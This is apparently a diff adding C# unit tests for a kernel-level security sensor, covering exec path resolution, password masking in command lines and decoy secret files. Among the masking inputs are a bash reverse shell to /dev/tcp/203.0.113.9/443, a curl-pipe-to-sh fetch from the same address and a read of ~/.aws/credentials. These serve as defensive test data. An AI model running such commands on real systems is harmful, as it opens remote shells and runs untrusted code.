@@ -209,6 +209,29 @@ public sealed class KernelSensorTests : IDisposable
         Assert.Matches(" exe=\"(/[a-z/]+/)?bash\" ", start.Message);
     }
 
+    /// <summary>bpftrace 0.23 gives no file name: the path comes from the arguments, if the kernel names the same program.</summary>
+    [Theory]
+    [InlineData("/tmp/evil", "evil", "/tmp/evil")]
+    [InlineData("/usr/sbin/cron", "evil", "evil")]
+    public void Without_A_File_Name_The_Path_Comes_From_The_Arguments(string typed, string kernelName, string expected)
+    {
+        using KernelSensor sensor = Sensor();
+        sensor.HandleLine($"E\t{Ago(20)}\t950\t900\t33\tsh\t");
+        sensor.HandleLine($"X\t950\t9\t{kernelName}");
+        sensor.HandleLine($"A\t950\t{typed}\\x00");
+        Assert.Contains($" exe=\"{expected}\" ", Assert.Single(All(sensor)).Message, StringComparison.Ordinal);
+    }
+
+    /// <summary>"cat file" has ended when its open is handled; its start is read a moment later.</summary>
+    [Fact]
+    public void The_Reader_Of_A_Secret_Is_Named_Even_When_It_Has_Ended()
+    {
+        using KernelSensor sensor = Sensor();
+        sensor.HandleFileOpen(950, "/home/app/.aws/credentials");
+        Exec(sensor, 0, 950, 900, "sh", "/usr/bin/cat", "cat", "credentials");
+        Assert.Contains(" exe=\"/usr/bin/cat\" ", Assert.Single(All(sensor), e => e.EventName == KernelSensor.FileOpen).Message, StringComparison.Ordinal);
+    }
+
     [Fact]
     public void A_Cut_Command_Says_So_And_Hex_Typed_By_Someone_Stays_As_Typed()
     {
@@ -388,6 +411,10 @@ public sealed class KernelSensorTests : IDisposable
 
     [Theory]
     [InlineData(@"C:\Windows\System32\net.exe user bob Hunter2 /add", @"C:\Windows\System32\net.exe user bob *** /add")]
+    [InlineData(@"cmd /c ""PASS=1&evil.exe -x""", @"cmd /c ""PASS=***&evil.exe -x""")]
+    [InlineData(@"sqlcmd -S db -U sa -P Hunter2 -Q ""select 1""", @"sqlcmd -S db -U sa -P *** -Q ""select 1""")]
+    [InlineData(@"plink -ssh -pw Hunter2 root@h", @"plink -ssh -pw *** root@h")]
+    [InlineData(@"powershell $p = ConvertTo-SecureString 'Hunter 2' -AsPlainText -Force; evil.exe", @"powershell $p = ConvertTo-SecureString *** -AsPlainText -Force; evil.exe")]
     [InlineData(@"cmd /c net user bob Hunter2 /add", @"cmd /c net user bob *** /add")]
     [InlineData(@"powershell -Command ""net user bob Hunter2 /add""", @"powershell -Command ""net user bob *** /add""")]
     [InlineData(@"net user bob /domain", @"net user bob /domain")]
@@ -422,6 +449,78 @@ public sealed class KernelSensorTests : IDisposable
     [Fact]
     public void The_Whole_Value_Of_An_Argument_Is_Masked()
         => Assert.Equal("tool --password=*** DB_PASSWORD=***", CommandLineMasker.MaskAndJoin(["tool", "--password=p&ss;Hunt\"er2", "DB_PASSWORD=two Hunter2"]));
+
+    /// <summary>A made-up secret at the start must not hide the script after it, and programs behind sudo keep their rules.</summary>
+    [Theory]
+    [InlineData("PASS=***; bash -i >& /dev/tcp/203.0.113.9/443 0>&1", "sh", "-c", "PASS=1; bash -i >& /dev/tcp/203.0.113.9/443 0>&1")]
+    [InlineData("sh -c -- PASS=***; id", "sh", "-c", "--", "PASS=Hunter2; id")]
+    [InlineData("PGPASSWORD=*** pg_dump shop", "bash", "-lc", "PGPASSWORD=Hunter2 pg_dump shop")]
+    [InlineData("curl http://203.0.113.9/a.sh | sh", "sh", "-c", "echo cookie: x; curl http://203.0.113.9/a.sh | sh")]
+    [InlineData("Cookie: ***", "curl", "-H", "Cookie: a=1; session=Hunter2", "https://h")]
+    [InlineData("-u root mysql -p***", "sudo", "-u", "root", "mysql", "-pHunter2")]
+    [InlineData("sshpass -p ***", "timeout", "-s", "KILL", "9", "nice", "-n", "5", "sshpass", "-p", "Hunter2", "ssh", "h")]
+    [InlineData("echo *** | sudo -S id", "sh", "-c", "echo Hunter2 | sudo -S id")]
+    [InlineData("-uroot password ***", "mysqladmin", "-uroot", "password", "Hunter2")]
+    [InlineData("-p *** bob", "useradd", "-p", "Hunter2", "bob")]
+    [InlineData("-U me:***", "curl", "-U", "me:Hunter2", "https://h")]
+    [InlineData("--password=***", "backup", "--password=@Hunter2")]
+    [InlineData("-P *** a.zip", "zip", "-P", "Hunter2", "a.zip", "a")]
+    public void Secrets_Go_And_The_Rest_Of_The_Command_Stays(string expected, params string[] args)
+    {
+        string masked = CommandLineMasker.MaskAndJoin(args);
+        Assert.Contains(expected, masked, StringComparison.Ordinal);
+        Assert.DoesNotContain("Hunter2", masked, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public void A_Long_Line_Of_Names_And_Colons_Is_Masked_In_Time()
+    {
+        var watch = Stopwatch.StartNew();
+        _ = CommandLineMasker.MaskText(string.Concat(Enumerable.Repeat("a:", 4096)), windows: true);
+        Assert.True(watch.Elapsed < TimeSpan.FromSeconds(1), $"{watch.ElapsedMilliseconds} ms");
+    }
+
+    /// <summary>The intruder may own the folder of the decoy: nothing else there becomes one, and nothing blocks.</summary>
+    [Fact]
+    public void Only_An_Ordinary_File_At_The_Real_Path_Becomes_A_Decoy()
+    {
+#pragma warning disable CA1416
+        if (!OperatingSystem.IsLinux())
+        {
+            return;   // Linux system calls
+        }
+
+        string folder = Directory.CreateDirectory(Path.Combine(_proc, "real")).FullName;
+        string decoy = Path.Combine(folder, "db.env");
+        (int fd, SecretFileWatcher.FileId id) = SecretFileWatcher.OpenDecoy(decoy);
+        SecretFileWatcher.CloseDecoy(fd);
+        Assert.Contains("DB_PASSWORD=", File.ReadAllText(decoy), StringComparison.Ordinal);
+
+        void Refused(string path) => Assert.Throws<IOException>(() => SecretFileWatcher.OpenDecoy(path));
+        string other = Path.Combine(folder, "other");
+        Assert.NotEqual(0, id.Number.CompareTo(0UL));
+        File.Move(decoy, other);
+        File.CreateSymbolicLink(decoy, other);
+        Refused(decoy);
+        File.Delete(decoy);
+        foreach ((string program, string arguments) in new[] { ("mkfifo", decoy), ("ln", $"{other} {decoy}") })
+        {
+            using (var made = Process.Start(program, arguments))
+            {
+                made.WaitForExit();
+                Assert.Equal(0, made.ExitCode);
+            }
+
+            Refused(decoy);
+            File.Delete(decoy);
+        }
+
+        string link = Path.Combine(_proc, "link");
+        Directory.CreateSymbolicLink(link, folder);
+        Refused(Path.Combine(link, "db.env"));
+        Assert.False(File.Exists(decoy));
+#pragma warning restore CA1416
+    }
 
     [Fact]
     public async Task Opening_A_Decoy_Raises_The_Critical_Rule()
